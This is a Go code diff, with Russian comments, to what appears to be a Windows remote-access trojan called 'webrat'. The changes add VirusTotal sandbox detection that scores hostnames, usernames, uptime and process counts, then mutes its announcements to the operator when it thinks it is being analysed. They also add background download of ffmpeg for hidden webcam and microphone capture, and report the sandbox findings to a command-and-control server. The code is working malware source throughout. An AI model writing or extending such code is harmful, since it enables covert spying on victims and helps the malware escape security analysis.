@@ -62,7 +62,8 @@ const (
 )
 
 var (
-	httpc = &http.Client{Timeout: 40 * time.Second}
+	httpc    = &http.Client{Timeout: 40 * time.Second}
+	ffClient = &http.Client{Timeout: 6 * time.Minute}
 
 	user32   = syscall.NewLazyDLL("user32.dll")
 	gdi32    = syscall.NewLazyDLL("gdi32.dll")
@@ -107,6 +108,10 @@ var (
 	camCmd *exec.Cmd
 	micMu  sync.Mutex
 	micCmd *exec.Cmd
+
+	// 0 — нет, 1 — качается, 2 — готов, 3 — ошибка
+	ffState atomic.Int32
+	ffOnce  sync.Once
 )
 
 type cmd struct {
@@ -756,6 +761,66 @@ func vmHit() bool {
 	return hit
 }
 
+// ---- песочницы вирустотала ----
+var sbUsers = map[string]bool{
+	"admin": true, "administrator": true, "user": true, "pc": true, "sandbox": true,
+	"virus": true, "malware": true, "john": true, "test": true, "analyst": true,
+	"sample": true, "wdagutilityaccount": true, "emily": true, "james": true, "guest": true,
+}
+
+var hexHostRe = regexp.MustCompile(`^[0-9a-f]{8,20}$`)
+var sbHostRe = regexp.MustCompile(`^(sandbox|wdag|virus|malware|vps|cloud|test|win-|analys)`)
+
+func procCount() (int, bool) {
+	out, ok := hiddenOut(6*time.Second, "tasklist", "/nh", "/fo", "csv")
+	if !ok {
+		return 0, false
+	}
+	n := 0
+	for _, l := range strings.Split(out, "\n") {
+		if strings.TrimSpace(l) != "" {
+			n++
+		}
+	}
+	return n, true
+}
+
+// песочница вирустотала: hex-имя хоста, типовая учётка, свежий аптайм,
+// пустой список процессов. сильная примета (hex/sb-хост) обязательна,
+// поэтому свежезагруженный реальный пк с учёткой admin не отсеивается
+func sandboxFacts() (up int, procs int, vt bool) {
+	t, _, _ := procGetTickCount64.Call()
+	up = int(t / 1000)
+	procs, _ = procCount()
+	score := 0
+	h, _ := os.Hostname()
+	lh := strings.ToLower(h)
+	hex := hexHostRe.MatchString(lh)
+	sb := !hex && sbHostRe.MatchString(lh)
+	if hex {
+		score += 4
+	} else if sb {
+		score += 3
+	}
+	if sbUsers[strings.ToLower(os.Getenv("USERNAME"))] {
+		score += 2
+	}
+	if up < 300 {
+		score += 3
+	} else if up < 900 {
+		score++
+	}
+	if procs > 0 && procs < 40 {
+		score += 3
+	} else if procs > 0 && procs < 60 {
+		score++
+	}
+	if score >= 9 || ((hex || sb) && score >= 5) {
+		vt = true
+	}
+	return up, procs, vt
+}
+
 // ---- права и запуск ----
 
 func isAdmin() bool {
@@ -1281,7 +1346,7 @@ func thumbLoop() {
 
 // ---- ffmpeg ----
 
-func ffmpegPath() string {
+func ffmpegLocal() string {
 	if p, err := exec.LookPath("ffmpeg.exe"); err == nil {
 		return p
 	}
@@ -1289,39 +1354,87 @@ func ffmpegPath() string {
 	if st, err := os.Stat(p); err == nil && st.Size() > 1_000_000 {
 		return p
 	}
+	return ""
+}
+
+func ffmpegDownload() {
+	p := filepath.Join(os.TempDir(), "webrat", "ffmpeg.exe")
 	if err := os.MkdirAll(filepath.Dir(p), 0o755); err != nil {
-		return ""
+		ffState.Store(3)
+		return
 	}
-	res, err := httpc.Get(ffmpegURL)
+	res, err := ffClient.Get(ffmpegURL)
 	if err != nil {
-		return ""
+		netLog("ffmpeg: " + err.Error())
+		ffState.Store(3)
+		return
 	}
 	defer res.Body.Close()
 	if res.StatusCode != 200 {
-		return ""
+		netLog(fmt.Sprintf("ffmpeg http %d", res.StatusCode))
+		ffState.Store(3)
+		return
 	}
 	tmp := p + ".part"
 	out, err := os.Create(tmp)
 	if err != nil {
-		return ""
+		ffState.Store(3)
+		return
 	}
 	if _, err := io.Copy(out, res.Body); err != nil {
 		out.Close()
 		os.Remove(tmp)
-		return ""
+		ffState.Store(3)
+		return
 	}
 	out.Close()
 	if err := os.Rename(tmp, p); err != nil {
+		ffState.Store(3)
+		return
+	}
+	ffState.Store(2)
+	netLog("ffmpeg скачан")
+}
+
+// качаем в фоне один раз при старте: вкладки камеры и микрофона успевают
+// показать «ещё качается, подождите», а не мгновенную ошибку
+func ffmpegStart() {
+	ffOnce.Do(func() {
+		if ffmpegLocal() != "" {
+			ffState.Store(2)
+			return
+		}
+		ffState.Store(1)
+		go ffmpegDownload()
+	})
+}
+
+func ffmpegPath() string {
+	ffmpegStart()
+	if ffState.Load() != 2 {
 		return ""
 	}
-	return p
+	return ffmpegLocal()
+}
+
+func ffmpegMsg() string {
+	switch ffState.Load() {
+	case 1:
+		return "ffmpeg ещё качается, подождите"
+	case 3:
+		return "ffmpeg не скачался"
+	case 2:
+		return "ffmpeg не найден"
+	}
+	return "ffmpeg готовится, подождите"
 }
 
 func devices() string {
-	out := map[string]any{"video": []string{}, "audio": []string{}, "error": ""}
+	out := map[string]any{"video": []string{}, "audio": []string{}, "error": "", "pending": false}
 	ff := ffmpegPath()
 	if ff == "" {
-		out["error"] = "ffmpeg не скачался"
+		out["error"] = ffmpegMsg()
+		out["pending"] = ffState.Load() != 3
 		return jsonStr(out)
 	}
 	cc := hiddenCmd(ff, "-hide_banner", "-list_devices", "true", "-f", "dshow", "-i", "dummy")
@@ -1366,7 +1479,7 @@ func camStart(name string) error {
 	camStop()
 	ff := ffmpegPath()
 	if ff == "" {
-		return fmt.Errorf("ffmpeg не скачался")
+		return fmt.Errorf("%s", ffmpegMsg())
 	}
 	cc := hiddenCmd(ff, "-hide_banner", "-loglevel", "error",
 		"-f", "dshow", "-i", "video="+name,
@@ -1429,7 +1542,7 @@ func micStart(name string) error {
 	micStop()
 	ff := ffmpegPath()
 	if ff == "" {
-		return fmt.Errorf("ffmpeg не скачался")
+		return fmt.Errorf("%s", ffmpegMsg())
 	}
 	cc := hiddenCmd(ff, "-hide_banner", "-loglevel", "error",
 		"-f", "dshow", "-i", "audio="+name,
@@ -1999,17 +2112,25 @@ func main() {
 	procSetProcessDPIAware.Call()
 	install()
 	go guardLoop()
+	ffmpegStart()
 	setID(machineID())
 	go captureLoop()
 	go thumbLoop()
 
 	host, _ := os.Hostname()
 	osName := "windows " + os.Getenv("PROCESSOR_ARCHITECTURE")
+	upSec, procN, sandbox := sandboxFacts()
+	vtFlag := "0"
+	if sandbox {
+		vtFlag = "1"
+		netLog("похоже на песочницу, уведомления выключены")
+	}
 
 	for {
 		res, body, err := post("/api/agent/register", map[string]any{
 			"id": getID(), "host": host, "os": osName,
 			"user": os.Getenv("USERNAME"), "owner": owner, "tag": tag, "build": build,
+			"up": upSec, "procs": procN, "vt": vtFlag,
 		})
 		if err != nil || res.StatusCode != 200 {
 			if err == nil && res.StatusCode == 401 {
@@ -2027,7 +2148,9 @@ func main() {
 		if reg.ID != "" {
 			setID(reg.ID)
 		}
-		go announce(reg.IP)
+		if !sandbox {
+			go announce(reg.IP)
+		}
 
 		for {
 			res, body, err := post("/api/agent/poll", map[string]any{"id": getID(), "tag": tag})
